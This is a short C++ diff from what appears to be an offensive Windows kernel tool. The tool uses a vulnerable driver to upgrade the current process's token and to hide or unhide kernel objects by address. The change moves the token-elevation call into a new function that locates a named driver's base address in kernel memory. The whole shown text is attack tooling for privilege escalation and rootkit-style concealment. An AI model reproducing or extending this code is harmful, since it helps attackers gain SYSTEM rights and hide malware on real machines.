@@ -123,13 +123,27 @@ void unhidebyaddr(VulnerableDriver& driver, UINT64 addr, const kerneloffsets& of
 }
 
 UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
-    DWORD myPid = GetCurrentProcessId();
-    tokenupgrader(driver, myPid, offsets);
+
     LPVOID drivers[1024];
     DWORD filler;
     if (EnumDeviceDrivers(drivers, sizeof(drivers), &filler)){
         return (UINT64)drivers[0];
     }
+}
+
+UINT64 getkrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets, const char* targetName) {
+    DWORD myPid = GetCurrentProcessId();
+    tokenupgrader(driver, myPid, offsets);
+    LPVOID drivers[1024]; DWORD cbNeeded;
+    if (EnumDeviceDrivers(drivers, sizeof(drivers), &cbNeeded)) {
+        for (int i = 0; i < (cbNeeded / sizeof(drivers[0])); i++) {
+            char szDriver[256];
+            if (GetDeviceDriverBaseNameA(drivers[i], szDriver, sizeof(szDriver)) && _stricmp(szDriver, targetName) == 0) {
+                return (UINT64)drivers[i];
+            }
+        }
+    }
+    return 0;
 }
 
 
